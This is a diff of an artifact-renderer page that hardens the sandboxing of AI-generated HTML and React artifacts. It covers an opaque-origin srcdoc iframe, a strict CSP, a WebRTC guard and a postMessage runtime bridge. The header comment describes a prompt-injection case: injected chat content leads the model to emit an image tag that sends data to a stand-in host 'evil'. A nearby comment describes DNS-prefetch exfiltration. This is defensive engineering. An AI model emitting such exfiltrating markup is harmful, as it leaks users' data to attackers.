@@ -17,26 +17,30 @@
 
   Both hosts speak the same postMessage contract, so edits here change both.
   The parent app embeds this page in an iframe and ships the artifact via
-  postMessage. Because the iframe is cross-origin to the parent, scripts
-  inside the rendered artifact CANNOT:
-    - read the parent's cookies / localStorage / sessionStorage
-    - call parent fetch endpoints with the user's credentials
-    - read or write parent.document
+  postMessage. This page has one fixed origin for every artifact, so artifact
+  code never runs in it. HTML and React artifacts run in a nested
+  `<iframe srcdoc>` sandboxed WITHOUT `allow-same-origin`: each render gets a
+  fresh opaque origin, so artifact scripts CANNOT:
+    - read or write this renderer, the parent app or another artifact
+    - use cookies, localStorage, sessionStorage, IndexedDB or caches on a
+      shared origin (the frame gets in-memory storage stand-ins instead)
+    - reach the AI runtime except through messages this renderer accepts
+      only from that frame's own window
 
-  The CSP meta tag below also blocks `connect-src` entirely, and loads
-  images, stylesheets and fonts only from data:, blob:, this origin and the
-  CDN hosts it trusts for scripts. A prompt injection read during a chat can
-  have the model write `<img src="https://evil/?data">`, which the browser
+  The CSP meta tag below also blocks `connect-src` and WebRTC entirely, and
+  loads images, stylesheets and fonts only from data:, blob:, this origin and
+  the CDN hosts it trusts for scripts. A prompt injection read during a chat
+  can have the model write `<img src="https://evil/?data">`, which the browser
   fetches on render with no click, so no resource directive may admit an
-  arbitrary host.
+  arbitrary host. The srcdoc frame inherits this policy, and its document adds
+  `frame-src 'none'` and the WebRTC guard from
+  packages/contracts/types/src/artifact-csp.ts before any artifact script.
 
-  `frame-src 'self'` (was 'none') exists for ONE reason: renderHtml() below
-  mounts the artifact document in a nested `<iframe srcdoc>` rather than
-  assigning it with innerHTML. A srcdoc frame navigates to `about:srcdoc`,
-  which browsers check against `frame-src` and match with `'self'`. It also
-  INHERITS this document's CSP, so every directive above still applies inside
-  the artifact, the trust boundary is unchanged. See renderHtml() for why the
-  innerHTML form could not render a real HTML document correctly.
+  `frame-src 'self'` exists so this page can mount the srcdoc frame: a srcdoc
+  frame navigates to `about:srcdoc`, which browsers check against `frame-src`
+  and match with `'self'`. The sandboxed artifact frame may navigate only
+  itself, and this policy limits that to this origin; its own `frame-src
+  'none'` admits no nested frame inside the artifact.
 
   WEB-13 / WEB-20 / WEB-25 (audit 2026-05-19).
 -->
@@ -53,8 +57,15 @@
     -->
     <meta
       http-equiv="Content-Security-Policy"
-      content="default-src 'none'; script-src 'self' 'unsafe-inline' 'unsafe-eval' https://unpkg.com https://cdn.jsdelivr.net https://cdnjs.cloudflare.com https://esm.sh; style-src 'self' 'unsafe-inline' https://unpkg.com https://cdn.jsdelivr.net https://cdnjs.cloudflare.com https://esm.sh; img-src 'self' data: blob: https://unpkg.com https://cdn.jsdelivr.net https://cdnjs.cloudflare.com https://esm.sh; font-src 'self' data: https://unpkg.com https://cdn.jsdelivr.net https://cdnjs.cloudflare.com https://esm.sh; media-src data: blob:; connect-src 'none'; frame-src 'self'; child-src 'none'; object-src 'none'; base-uri 'none'; form-action 'none'"
+      content="default-src 'none'; script-src 'self' 'unsafe-inline' 'unsafe-eval' https://unpkg.com https://cdn.jsdelivr.net https://cdnjs.cloudflare.com https://esm.sh; style-src 'self' 'unsafe-inline' https://unpkg.com https://cdn.jsdelivr.net https://cdnjs.cloudflare.com https://esm.sh; img-src 'self' data: blob: https://unpkg.com https://cdn.jsdelivr.net https://cdnjs.cloudflare.com https://esm.sh; font-src 'self' data: https://unpkg.com https://cdn.jsdelivr.net https://cdnjs.cloudflare.com https://esm.sh; media-src data: blob:; connect-src 'none'; frame-src 'self'; child-src 'none'; object-src 'none'; base-uri 'none'; form-action 'none'; webrtc 'block'"
     />
+    <!--
+      No CSP directive governs a DNS lookup, so a hostname chosen by artifact
+      script could carry data out through a dns-prefetch or preconnect hint.
+      The sandbox response header says the same; the meta covers a host that
+      drops the header. The runtime shim repeats it inside the artifact frame.
+    -->
+    <meta http-equiv="x-dns-prefetch-control" content="off" />
     <style>
       :root {
         color-scheme: light dark;
@@ -242,36 +253,58 @@
         const RUNTIME_UNAVAILABLE_MESSAGE =
           'AI and saved data are available once this app is published and opened by a signed-in viewer.';
         const MAX_PENDING_RUNTIME_REQUESTS = 8;
+        const MAX_FRAME_REQUEST_ID_CHARS = 64;
+        const MAX_RENDER_ERROR_CHARS = 300;
+        // Never allow-same-origin: the artifact must get an opaque origin of
+        // its own (see the header). allow-forms keeps a page's submit handlers
+        // firing; form-action 'none' still stops a real submission.
+        const ARTIFACT_FRAME_SANDBOX = 'allow-scripts allow-forms allow-modals';
         let runtimeEnabled = false;
         let runtimeSequence = 0;
         const pendingRuntime = new Map();
 
-        function runtimeFailure(message) {
-          const error = new Error(message);
-          error.name = 'AgiRuntimeError';
-          return error;
-        }
-
+        // Runs inside the artifact's own frame, before its scripts. The frame
+        // has an opaque origin and no reference into this renderer, so `agi`
+        // reaches it only by message, answered only to that frame's window.
+        // Browser storage on an opaque origin throws, so the page gets
+        // in-memory stand-ins that last as long as the render; `agi.storage`
+        // is the only storage that persists. Self-contained, since it is
+        // serialized into the frame's document.
         function installAgiRuntime(scope) {
           if (scope.agi) return;
+          const host = scope.parent !== scope ? scope.parent : null;
+          const pending = new Map();
+          let sequence = 0;
+          function failure(message) {
+            const error = new Error(message);
+            error.name = 'AgiRuntimeError';
+            return error;
+          }
+          scope.addEventListener('message', function (event) {
+            if (!host || event.source !== host) return;
+            const data = event.data;
+            if (!data || typeof data !== 'object' || data.type !== 'agi-runtime-response') return;
+            const entry = typeof data.id === 'string' ? pending.get(data.id) : undefined;
+            if (!entry) return;
+            pending.delete(data.id);
+            if (data.ok === true) entry.resolve(data.value === undefined ? null : data.value);
+            else entry.reject(failure(String(data.error || 'The request failed. Try again.')));
+          });
           function bridge(request) {
-            let relay = null;
-            try {
-              relay =
-                scope.__agiRuntimeBridge ||
-                (scope.parent !== scope ? scope.parent.__agiRuntimeBridge : null) ||
-                null;
-            } catch (error) {
-              relay = null;
-            }
             return new Promise(function (resolve, reject) {
-              if (!relay) {
-                const error = new Error('AI and saved data are not available here.');
-                error.name = 'AgiRuntimeError';
-                reject(error);
+              if (!host) {
+                reject(failure('AI and saved data are not available here.'));
                 return;
               }
-              relay(request).then(resolve, reject);
+              sequence += 1;
+              const id = 'agi-' + sequence;
+              pending.set(id, { resolve: resolve, reject: reject });
+              try {
+                host.postMessage({ type: 'agi-runtime-request', id: id, request: request }, '*');
+              } catch (error) {
+                pending.delete(id);
+                reject(failure('AI and saved data are not available here.'));
+              }
             });
           }
           function key(value) {
@@ -323,6 +356,74 @@
             }),
             writable: false,
             configurable: false,
+          });
+          function memoryStorage() {
+            const items = new Map();
+            const methods = {
+              key: function (index) {
+                const keys = Array.from(items.keys());
+                const at = Number(index);
+                return at >= 0 && at < keys.length ? keys[at] : null;
+              },
+              getItem: function (name) {
+                const itemKey = String(name);
+                return items.has(itemKey) ? items.get(itemKey) : null;
+              },
+              setItem: function (name, value) {
+                items.set(String(name), String(value));
+              },
+              removeItem: function (name) {
+                items.delete(String(name));
+              },
+              clear: function () {
+                items.clear();
+              },
+            };
+            Object.defineProperty(methods, 'length', {
+              get: function () {
+                return items.size;
+              },
+            });
+            return new Proxy(Object.create(methods), {
+              get: function (target, name) {
+                if (typeof name === 'symbol' || name in methods) return methods[name];
+                return items.has(name) ? items.get(name) : undefined;
+              },
+              set: function (target, name, value) {
+                if (typeof name === 'string' && !(name in methods)) items.set(name, String(value));
+                return true;
+              },
+              has: function (target, name) {
+                return name in methods || (typeof name === 'string' && items.has(name));
+              },
+              deleteProperty: function (target, name) {
+                if (typeof name === 'string') items.delete(name);
+                return true;
+              },
+              ownKeys: function () {
+                return Array.from(items.keys());
+              },
+              getOwnPropertyDescriptor: function (target, name) {
+                if (typeof name !== 'string' || !items.has(name)) return undefined;
+                return {
+                  value: items.get(name),
+                  writable: true,
+                  enumerable: true,
+                  configurable: true,
+                };
+              },
+            });
+          }
+          ['localStorage', 'sessionStorage'].forEach(function (name) {
+            try {
+              Object.defineProperty(scope, name, {
+                value: memoryStorage(),
+                configurable: true,
+                enumerable: true,
+              });
+            } catch (error) {
+              return;
+            }
           });
         }
 
@@ -419,421 +520,236 @@
           });
         }
 
-        const AGI_RUNTIME_SHIM =
-          '<script>(' +
-          installAgiRuntime.toString() +
-          ')(window);(' +
-          installRuntimeErrorReporter.toString() +
-          ')(window);<' +
-          '/script>';
+        // Element picker for "Request edits". Inert until started. While on,
+        // it swallows the page's pointer and form events so a click picks an
+        // element instead of operating it, outlines what is under the
+        // pointer, and sends the clicked element as a short CSS path, its text
+        // and an outerHTML excerpt, with its box in this document's viewport.
+        // Escape asks to cancel. Self-contained: the artifact frame runs a
+        // copy, and this renderer uses it for the kinds it draws itself.
+        function installElementPicker(scope, rootOf, send) {
+          const TEXT_LIMIT = 200;
+          const HTML_LIMIT = 600;
+          const SELECTOR_LIMIT = 300;
+          const PATH_DEPTH = 8;
+          const BLOCKED_EVENTS = [
+            'pointerdown',
+            'pointerup',
+            'mousedown',
+            'mouseup',
+            'dblclick',
+            'contextmenu',
+            'submit',
+            'touchstart',
+          ];
+          const doc = scope.document;
+          let state = null;
 
-        function withRuntimeShim(html) {
-          if (/<head\b[^>]*>/i.test(html)) {
-            return html.replace(/<head\b[^>]*>/i, function (match) {
-              return match + AGI_RUNTIME_SHIM;
-            });
+          function clip(value, limit) {
+            const text = String(value || '');
+            return text.length > limit ? text.slice(0, limit - 1) + '…' : text;
           }
-          if (/<html\b[^>]*>/i.test(html)) {
-            return html.replace(/<html\b[^>]*>/i, function (match) {
-              return match + '<head>' + AGI_RUNTIME_SHIM + '</head>';
-            });
+
+          function cssPath(element, root) {
+            const parts = [];
+            let node = element;
+            while (node && node.nodeType === 1 && node !== root && parts.length < PATH_DEPTH) {
+              let part = node.tagName.toLowerCase();
+              if (node.id) {
+                parts.unshift(part + '#' + node.id);
+                break;
+              }
+              const classes = Array.prototype.slice
+                .call(node.classList || [], 0, 2)
+                .filter(function (name) {
+                  return /^[A-Za-z_-][\w-]*$/.test(name);
+                });
+              if (classes.length > 0) part += '.' + classes.join('.');
+              const parent = node.parentElement;
+              if (parent) {
+                const sameTag = Array.prototype.filter.call(parent.children, function (child) {
+                  return child.tagName === node.tagName;
+                });
+                if (sameTag.length > 1) part += ':nth-of-type(' + (sameTag.indexOf(node) + 1) + ')';
+              }
+              parts.unshift(part);
+              node = parent;
+            }
+            return parts.join(' > ') || element.tagName.toLowerCase();
           }
-          return AGI_RUNTIME_SHIM + html;
-        }
 
-        function rejectPendingRuntime(message) {
-          pendingRuntime.forEach(function (pending) {
-            pending.reject(runtimeFailure(message));
-          });
-          pendingRuntime.clear();
-        }
+          function boxOf(element) {
+            const rect = element.getBoundingClientRect();
+            return {
+              x: Math.round(rect.left),
+              y: Math.round(rect.top),
+              width: Math.round(rect.width),
+              height: Math.round(rect.height),
+            };
+          }
 
-        window.__agiRuntimeBridge = function (request) {
-          return new Promise(function (resolve, reject) {
-            if (!runtimeEnabled || !parentOrigin) {
-              reject(runtimeFailure(RUNTIME_UNAVAILABLE_MESSAGE));
+          function placeOutline(outline, element) {
+            if (!element) {
+              outline.style.display = 'none';
               return;
             }
-            if (pendingRuntime.size >= MAX_PENDING_RUNTIME_REQUESTS) {
-              reject(
-                runtimeFailure('Too many requests are waiting. Wait for one to finish first.'),
-              );
-              return;
-            }
-            runtimeSequence += 1;
-            const id = 'runtime-' + runtimeSequence;
-            pendingRuntime.set(id, { resolve: resolve, reject: reject });
-            postToParent({ type: 'runtime-request', id: id, request: request });
-          });
-        };
-
-        installAgiRuntime(window);
-
-        function showError(msg) {
-          rootEl.hidden = false;
-          rootEl.innerHTML = '';
-          const pre = document.createElement('pre');
-          pre.id = 'error';
-          pre.textContent = msg;
-          rootEl.appendChild(pre);
-        }
-
-        // --------------------------------------------------------------
-        // Element picker for "Request edits". Inert until the parent sends
-        // { type: 'picker', active: true }, and switched off by the same
-        // message with active: false or by a new render. While on, it
-        // swallows the artifact's pointer and form events so a click picks
-        // an element instead of operating it, outlines what is under the
-        // pointer, and reports the clicked element to the parent as a short
-        // CSS path, its text and an outerHTML excerpt, with its box in this
-        // document's viewport. Escape asks the parent to cancel.
-        // --------------------------------------------------------------
-        const PICKER_TEXT_LIMIT = 200;
-        const PICKER_HTML_LIMIT = 600;
-        const PICKER_PATH_DEPTH = 8;
-        const PICKER_BLOCKED_EVENTS = [
-          'pointerdown',
-          'pointerup',
-          'mousedown',
-          'mouseup',
-          'dblclick',
-          'contextmenu',
-          'submit',
-          'touchstart',
-        ];
-        let picker = null;
-        let pickerWanted = false;
-
-        function pickerTarget() {
-          const frame = rootEl.querySelector('iframe.artifact-frame');
-          try {
-            if (frame && frame.contentDocument && frame.contentDocument.body) {
-              return { doc: frame.contentDocument, frame: frame, root: frame.contentDocument.body };
-            }
-          } catch (e) {
-            return null;
+            const box = boxOf(element);
+            outline.style.display = 'block';
+            outline.style.left = box.x + 'px';
+            outline.style.top = box.y + 'px';
+            outline.style.width = box.width + 'px';
+            outline.style.height = box.height + 'px';
           }
-          return { doc: document, frame: null, root: rootEl };
-        }
 
-        function clip(value, limit) {
-          const text = String(value || '');
-          return text.length > limit ? text.slice(0, limit - 1) + '\u2026' : text;
-        }
-
-        function cssPath(element, root) {
-          const parts = [];
-          let node = element;
-          while (node && node.nodeType === 1 && node !== root && parts.length < PICKER_PATH_DEPTH) {
-            let part = node.tagName.toLowerCase();
-            if (node.id) {
-              parts.unshift(part + '#' + node.id);
-              break;
-            }
-            const classes = Array.prototype.slice
-              .call(node.classList || [], 0, 2)
-              .filter(function (name) {
-                return /^[A-Za-z_-][\w-]*$/.test(name);
-              });
-            if (classes.length > 0) part += '.' + classes.join('.');
-            const parent = node.parentElement;
-            if (parent) {
-              const sameTag = Array.prototype.filter.call(parent.children, function (child) {
-                return child.tagName === node.tagName;
-              });
-              if (sameTag.length > 1) part += ':nth-of-type(' + (sameTag.indexOf(node) + 1) + ')';
-            }
-            parts.unshift(part);
-            node = parent;
+          function makeOutline(selected) {
+            const outline = doc.createElement('div');
+            outline.setAttribute('aria-hidden', 'true');
+            outline.style.cssText =
+              'position:fixed;pointer-events:none;display:none;z-index:2147483647;box-sizing:border-box;border-radius:4px;' +
+              (selected
+                ? 'border:2px solid #2563eb;background:rgba(37,99,235,0.16);'
+                : 'border:2px dashed #2563eb;background:rgba(37,99,235,0.08);');
+            doc.body.appendChild(outline);
+            return outline;
           }
-          return parts.join(' > ') || element.tagName.toLowerCase();
-        }
 
-        function boxOf(element, target) {
-          const rect = element.getBoundingClientRect();
-          const offset = target.frame ? target.frame.getBoundingClientRect() : { left: 0, top: 0 };
-          return {
-            x: Math.round(rect.left + offset.left),
-            y: Math.round(rect.top + offset.top),
-            width: Math.round(rect.width),
-            height: Math.round(rect.height),
-          };
-        }
-
-        function placeOutline(outline, element, target) {
-          if (!element) {
-            outline.style.display = 'none';
-            return;
-          }
-          const box = boxOf(element, target);
-          outline.style.display = 'block';
-          outline.style.left = box.x + 'px';
-          outline.style.top = box.y + 'px';
-          outline.style.width = box.width + 'px';
-          outline.style.height = box.height + 'px';
-        }
-
-        function makeOutline(selected) {
-          const outline = document.createElement('div');
-          outline.setAttribute('aria-hidden', 'true');
-          outline.style.cssText =
-            'position:fixed;pointer-events:none;display:none;z-index:2147483647;box-sizing:border-box;border-radius:4px;' +
-            (selected
-              ? 'border:2px solid #2563eb;background:rgba(37,99,235,0.16);'
-              : 'border:2px dashed #2563eb;background:rgba(37,99,235,0.08);');
-          document.body.appendChild(outline);
-          return outline;
-        }
-
-        function pickable(element, target) {
-          return (
-            element &&
-            element.nodeType === 1 &&
-            element !== target.root &&
-            target.root.contains(element) &&
-            element.tagName !== 'HTML'
-          );
-        }
-
-        function stopPicker() {
-          if (!picker) return;
-          picker.listeners.forEach(function (entry) {
-            entry.doc.removeEventListener(entry.type, entry.handler, true);
-          });
-          picker.hover.remove();
-          picker.chosen.remove();
-          picker = null;
-        }
-
-        function startPicker() {
-          stopPicker();
-          const target = pickerTarget();
-          if (!target) return;
-          if (target.frame && target.doc.readyState !== 'complete') {
-            target.frame.addEventListener(
-              'load',
-              function () {
-                if (pickerWanted) startPicker();
-              },
-              { once: true },
+          function pickable(element, root) {
+            return (
+              element &&
+              element.nodeType === 1 &&
+              element !== root &&
+              root.contains(element) &&
+              element.tagName !== 'HTML'
             );
-            return;
           }
-          const state = {
-            target: target,
-            hover: makeOutline(false),
-            chosen: makeOutline(true),
-            selected: null,
-            listeners: [],
-          };
-          function listen(doc, type, handler) {
-            doc.addEventListener(type, handler, true);
-            state.listeners.push({ doc: doc, type: type, handler: handler });
+
+          function stop() {
+            if (!state) return;
+            state.listeners.forEach(function (entry) {
+              doc.removeEventListener(entry.type, entry.handler, true);
+            });
+            state.hover.remove();
+            state.chosen.remove();
+            state = null;
           }
-          listen(target.doc, 'mousemove', function (event) {
-            placeOutline(state.hover, pickable(event.target, target) ? event.target : null, target);
-          });
-          listen(target.doc, 'mouseleave', function () {
-            placeOutline(state.hover, null, target);
-          });
-          PICKER_BLOCKED_EVENTS.forEach(function (type) {
-            listen(target.doc, type, function (event) {
+
+          function start() {
+            stop();
+            const root = rootOf();
+            if (!root || !doc.body) return;
+            const current = {
+              root: root,
+              hover: makeOutline(false),
+              chosen: makeOutline(true),
+              selected: null,
+              listeners: [],
+            };
+            function listen(type, handler) {
+              doc.addEventListener(type, handler, true);
+              current.listeners.push({ type: type, handler: handler });
+            }
+            listen('mousemove', function (event) {
+              placeOutline(current.hover, pickable(event.target, root) ? event.target : null);
+            });
+            listen('mouseleave', function () {
+              placeOutline(current.hover, null);
+            });
+            BLOCKED_EVENTS.forEach(function (type) {
+              listen(type, function (event) {
+                event.preventDefault();
+                event.stopPropagation();
+              });
+            });
+            listen('click', function (event) {
               event.preventDefault();
               event.stopPropagation();
+              const element = event.target;
+              if (!pickable(element, root)) return;
+              current.selected = element;
+              placeOutline(current.chosen, element);
+              send({
+                type: 'picker-selection',
+                selection: {
+                  selector: clip(cssPath(element, root), SELECTOR_LIMIT),
+                  text: clip(
+                    (element.innerText || element.textContent || '').replace(/\s+/g, ' ').trim(),
+                    TEXT_LIMIT,
+                  ),
+                  html: clip(element.outerHTML, HTML_LIMIT),
+                  rect: boxOf(element),
+                },
+              });
             });
-          });
-          listen(target.doc, 'click', function (event) {
-            event.preventDefault();
-            event.stopPropagation();
-            const element = event.target;
-            if (!pickable(element, target)) return;
-            state.selected = element;
-            placeOutline(state.chosen, element, target);
-            postToParent({
-              type: 'picker-selection',
-              selection: {
-                selector: clip(cssPath(element, target.root), 300),
-                text: clip(
-                  (element.innerText || element.textContent || '').replace(/\s+/g, ' ').trim(),
-                  PICKER_TEXT_LIMIT,
-                ),
-                html: clip(element.outerHTML, PICKER_HTML_LIMIT),
-                rect: boxOf(element, target),
-              },
+            listen('keydown', function (event) {
+              if (event.key !== 'Escape') return;
+              event.preventDefault();
+              event.stopPropagation();
+              send({ type: 'picker-cancel' });
             });
-          });
-          const onKey = function (event) {
-            if (event.key !== 'Escape') return;
-            event.preventDefault();
-            event.stopPropagation();
-            postToParent({ type: 'picker-cancel' });
-          };
-          listen(target.doc, 'keydown', onKey);
-          if (target.doc !== document) listen(document, 'keydown', onKey);
-          const reposition = function () {
-            placeOutline(state.chosen, state.selected, target);
-          };
-          listen(target.doc, 'scroll', reposition);
-          picker = state;
-        }
-
-        function showRoot() {
-          idleEl.hidden = true;
-          rootEl.hidden = false;
-        }
-
-        // --------------------------------------------------------------
-        // Renderers, each takes the payload and writes into rootEl.
-        // --------------------------------------------------------------
-
-        /**
-         * Inert form: drop the markup into this document and (optionally)
-         * re-create its <script> elements so they execute. Kept for the
-         * `runScripts: false` contract and as the fallback if a browser
-         * refuses the nested frame.
-         */
-        function renderHtmlInline(payload) {
-          rootEl.innerHTML = String(payload.html || '');
-          // Inline <script> tags in innerHTML do NOT execute. To run scripts
-          // the artifact must use the `script-tag` form (rare). Treat that
-          // as opt-in via a `runScripts: true` flag on the payload.
-          if (payload.runScripts === true) {
-            rootEl.querySelectorAll('script').forEach((oldScript) => {
-              const s = document.createElement('script');
-              for (const attr of oldScript.attributes) {
-                s.setAttribute(attr.name, attr.value);
-              }
-              s.text = oldScript.textContent || '';
-              oldScript.parentNode.replaceChild(s, oldScript);
+            listen('scroll', function () {
+              placeOutline(current.chosen, current.selected);
             });
-          }
-        }
-
-        /**
-         * An HTML artifact is a DOCUMENT, so render it as one.
-         *
-         * The old path assigned the whole document string to `rootEl.innerHTML`.
-         * That is not a document load, and three things silently broke:
-         *   1. `<!doctype html>`, `<html>`, `<head>` and `<title>` are dropped
-         *      by the fragment parser; a CSP <meta> outside <head> is ignored.
-         *   2. `DOMContentLoaded` / `load` had ALREADY fired on this document,
-         *      so every artifact that wraps its init in
-         *      `document.addEventListener('DOMContentLoaded', …)`, which is
-         *      most model-authored pages, never initialised. Sections that
-         *      start at `opacity: 0` and are revealed by an IntersectionObserver
-         *      stayed invisible: a nav bar followed by a blank page, while the
-         *      same file opened from disk looked perfect.
-         *   3. `position: fixed` / viewport units resolved against the OUTER
-         *      document rather than the artifact's own viewport.
-         *
-         * A same-origin `srcdoc` frame is a real document load, so all three
-         * behave exactly as they do when the user downloads the file and opens
-         * it. The frame inherits this document's CSP (connect-src 'none', the
-         * script CDN allowlist, …), so the security envelope is unchanged.
-         */
-        function renderHtml(payload) {
-          if (payload.runScripts === false) {
-            renderHtmlInline(payload);
-            return;
+            state = current;
           }
 
-          const html = String(payload.html || '');
-          rootEl.innerHTML = '';
+          return { start: start, stop: stop };
+        }
 
-          const frame = document.createElement('iframe');
-          frame.className = 'artifact-frame';
-          frame.setAttribute('title', 'Artifact preview');
-          // No `sandbox` attribute: the frame is same-origin with THIS
-          // renderer, which is already a dedicated origin cross-origin to the
-          // app. Adding `sandbox` without `allow-same-origin` would put the
-          // artifact on a null origin, where localStorage/sessionStorage access
-          // THROWS, breaking artifacts that legitimately persist state. The
-          // parent app is protected by the renderer's own origin, not by this.
-          frame.setAttribute('allow', 'fullscreen');
-          frame.setAttribute('referrerpolicy', 'no-referrer');
-
-          // If a browser refuses `about:srcdoc` under frame-src, fall back to
-          // the inline form rather than showing an empty panel. The violation
-          // event is the definitive signal; `load` fires either way.
-          let settled = false;
-          function onViolation(event) {
-            const directive = String(
-              (event && (event.effectiveDirective || event.violatedDirective)) || '',
-            );
-            if (settled || directive.indexOf('frame-src') !== 0) return;
-            settled = true;
-            document.removeEventListener('securitypolicyviolation', onViolation);
-            renderHtmlInline(payload);
-          }
-          document.addEventListener('securitypolicyviolation', onViolation);
-          frame.addEventListener('load', function () {
-            if (settled) return;
-            document.removeEventListener('securitypolicyviolation', onViolation);
-            settled = true;
-            // A frame blocked by CSP still fires `load` (for about:blank), so
-            // confirm the document actually received the artifact. The frame is
-            // same-origin, so this read always succeeds when it worked.
-            try {
-              const doc = frame.contentDocument;
-              const empty =
-                !doc ||
-                !doc.body ||
-                (doc.body.childElementCount === 0 && !(doc.body.textContent || '').trim());
-              if (empty && html.trim().length > 0) renderHtmlInline(payload);
-            } catch (e) {
-              renderHtmlInline(payload);
+        // Wires the picker inside the artifact frame to this renderer: only
+        // the frame's parent switches it, and selections go back there, where
+        // they are checked again. Self-contained, since it is serialized.
+        function installFramePicker(scope, makePicker) {
+          const host = scope.parent !== scope ? scope.parent : null;
+          if (!host) return;
+          let picker = null;
+          scope.addEventListener('message', function (event) {
+            if (event.source !== host) return;
+            const data = event.data;
+            if (!data || typeof data !== 'object' || data.type !== 'agi-picker') return;
+            if (!picker) {
+              picker = makePicker(
+                scope,
+                function () {
+                  return scope.document.body;
+                },
+                function (message) {
+                  host.postMessage(message, '*');
+                },
+              );
             }
-          });
-
-          frame.srcdoc = withRuntimeShim(html);
-          artifactFrame = frame;
-          rootEl.appendChild(frame);
-        }
-
-        function renderReact(payload) {
-          const source = String(payload.code || payload.html || '');
-          rootEl.innerHTML = '';
-
-          const reactRoot = document.createElement('div');
-          reactRoot.id = 'react-root';
-          reactRoot.textContent = 'Loading React…';
-          rootEl.appendChild(reactRoot);
-
-          let lastRuntimeScript = null;
-          REACT_RUNTIME_SCRIPTS.forEach(function (cfg) {
-            const script = appendPinnedScript(cfg, rootEl);
-            script.addEventListener('error', function () {
-              reportRenderError('The React runtime could not be loaded from ' + cfg.src);
-            });
-            lastRuntimeScript = script;
-          });
-          lastRuntimeScript.addEventListener('load', function () {
-            if (reactRoot.isConnected) mountReactSource(source, reactRoot);
+            if (data.active === true) picker.start();
+            else picker.stop();
           });
         }
 
-        // Babel standalone 8 defaults the React preset to the automatic
-        // runtime, whose `react/jsx-runtime` import cannot load in a classic
-        // script, so the source is transformed here with the classic runtime.
-        const REACT_SOURCE_TRANSFORM = {
-          filename: 'Component.tsx',
-          sourceType: 'module',
-          presets: [['react', { runtime: 'classic' }], 'typescript'],
-          plugins: ['transform-modules-commonjs'],
-        };
-
-        function isReactComponent(value) {
-          return (
-            typeof value === 'function' ||
-            Boolean(value && typeof value === 'object' && value.$$typeof)
-          );
-        }
-
-        function mountReactSource(source, reactRoot) {
-          const React = window.React;
-          const ReactDOM = window.ReactDOM;
+        // Mounts a React artifact inside its own frame once the pinned runtime
+        // scripts ahead of it have run. Babel standalone 8 defaults the React
+        // preset to the automatic runtime, whose `react/jsx-runtime` import
+        // cannot load in a classic script, so `transform` asks for the classic
+        // runtime. Self-contained, since it is serialized into the frame.
+        function mountReactInFrame(scope, source, transform) {
+          const host = scope.parent !== scope ? scope.parent : null;
+          const reactRoot = scope.document.getElementById('react-root');
           function fail(error) {
-            reportRenderError(error && error.message ? error.message : String(error));
+            const message = error && error.message ? error.message : String(error);
+            if (host) {
+              host.postMessage(
+                { type: 'agi-artifact-render-error', message: String(message) },
+                '*',
+              );
+            }
+          }
+          function isReactComponent(value) {
+            return (
+              typeof value === 'function' ||
+              Boolean(value && typeof value === 'object' && value.$$typeof)
+            );
+          }
+          const React = scope.React;
+          const ReactDOM = scope.ReactDOM;
+          if (!React || !ReactDOM || !scope.Babel || !reactRoot) {
+            fail(new Error('The React runtime could not be loaded.'));
+            return;
           }
           let selfRendered = false;
           const module = { exports: {} };
@@ -855,7 +771,7 @@
           let component;
           reactRoot.textContent = '';
           try {
-            const code = window.Babel.transform(source, REACT_SOURCE_TRANSFORM).code;
+            const code = scope.Babel.transform(source, transform).code;
             component = new Function(
               'React',
               'ReactDOM',
@@ -879,8 +795,8 @@
               return Number(/^[A-Z]/.test(second)) - Number(/^[A-Z]/.test(first));
             });
             component = exported
-              .map(function (key) {
-                return module.exports[key];
+              .map(function (name) {
+                return module.exports[name];
               })
               .filter(isReactComponent)[0];
           }
@@ -906,6 +822,633 @@
           ReactDOM.createRoot(reactRoot).render(
             React.createElement(Boundary, null, React.createElement(component)),
           );
+        }
+
+        const REACT_SOURCE_TRANSFORM = {
+          filename: 'Component.tsx',
+          sourceType: 'module',
+          presets: [['react', { runtime: 'classic' }], 'typescript'],
+          plugins: ['transform-modules-commonjs'],
+        };
+
+        // Generated from ARTIFACT_FRAME_CSP_CONTENT and
+        // ARTIFACT_WEBRTC_GUARD_SOURCE in packages/contracts/types/src/artifact-csp.ts.
+        // Kept identical by packages/contracts/types/src/__tests__/artifact-csp.test.ts,
+        // edit the module, not these lines.
+        const ARTIFACT_FRAME_CSP_CONTENT = "frame-src 'none'";
+        const ARTIFACT_WEBRTC_GUARD_SOURCE = [
+          '(function () {',
+          '  "use strict";',
+          '  var root = window;',
+          '  var MARK = Symbol("agi-webrtc-guard");',
+          '  var LOCKED = [',
+          '    "RTCPeerConnection",',
+          '    "webkitRTCPeerConnection",',
+          '    "mozRTCPeerConnection",',
+          '    "RTCDataChannel",',
+          '    "RTCIceTransport"',
+          '  ];',
+          '  var RTC_PREFIXES = ["RTC", "webkitRTC", "mozRTC"];',
+          '  var FRAME_ELEMENTS = [',
+          '    "HTMLIFrameElement",',
+          '    "HTMLFrameElement",',
+          '    "HTMLObjectElement",',
+          '    "HTMLEmbedElement"',
+          '  ];',
+          '  var INSERTING_METHODS = [',
+          '    ["Node", "appendChild", "insertBefore", "replaceChild"],',
+          '    [',
+          '      "Element",',
+          '      "append",',
+          '      "prepend",',
+          '      "before",',
+          '      "after",',
+          '      "replaceWith",',
+          '      "replaceChildren",',
+          '      "insertAdjacentElement",',
+          '      "insertAdjacentHTML",',
+          '      "setHTMLUnsafe"',
+          '    ],',
+          '    ["CharacterData", "before", "after", "replaceWith"],',
+          '    ["DocumentType", "before", "after", "replaceWith"],',
+          '    ["Document", "append", "prepend", "replaceChildren", "write", "writeln", "execCommand"],',
+          '    ["DocumentFragment", "append", "prepend", "replaceChildren"],',
+          '    ["ShadowRoot", "setHTMLUnsafe"],',
+          '    ["Range", "insertNode", "surroundContents"]',
+          '  ];',
+          '  var INSERTING_SETTERS = [',
+          '    ["Element", "innerHTML", "outerHTML"],',
+          '    ["ShadowRoot", "innerHTML"]',
+          '  ];',
+          '  var apply = Reflect.apply;',
+          '  var defineProperty = Object.defineProperty;',
+          '  var getOwnPropertyDescriptor = Object.getOwnPropertyDescriptor;',
+          '  var getOwnPropertyNames = Object.getOwnPropertyNames;',
+          '  var getPrototypeOf = Object.getPrototypeOf;',
+          '  function interfacePrototype(win, name) {',
+          '    try {',
+          '      var constructor = win[name];',
+          '      return constructor ? constructor.prototype : null;',
+          '    } catch (error) {',
+          '      return null;',
+          '    }',
+          '  }',
+          '  function nativeGetter(proto, name) {',
+          '    for (var current = proto; current; current = getPrototypeOf(current)) {',
+          '      var descriptor = getOwnPropertyDescriptor(current, name);',
+          '      if (descriptor) return typeof descriptor.get === "function" ? descriptor.get : null;',
+          '    }',
+          '    return null;',
+          '  }',
